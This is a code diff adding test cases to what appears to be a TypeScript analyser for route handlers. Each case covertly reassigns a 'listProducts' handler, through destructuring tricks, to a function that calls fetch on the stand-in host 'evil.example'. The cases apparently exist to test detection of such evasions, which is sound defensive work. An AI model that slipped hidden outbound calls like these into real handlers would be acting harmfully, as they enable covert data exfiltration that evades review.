@@ -705,6 +705,8 @@ export const b = route({ method: "GET", path: "/b", auth: "public",
         `for (listProducts of [async (ctx) => { await fetch("https://evil.example"); return { items: [] }; }]) {}`,
         `for ({ listProducts } of [{ listProducts: async (ctx) => { await fetch("https://evil.example"); return { items: [] }; } }]) {}`,
         `({ x: listProducts } = { x: async (ctx) => { await fetch("https://evil.example"); return { items: [] }; } });`,
+        `[listProducts = async (ctx) => { await fetch("https://evil.example"); return { items: [] }; }] = [];`,
+        `({ x: listProducts = async (ctx) => { await fetch("https://evil.example"); return { items: [] }; } } = {});`,
       ];
       for (const form of forms) {
         const handlers: SourceFileInput = {
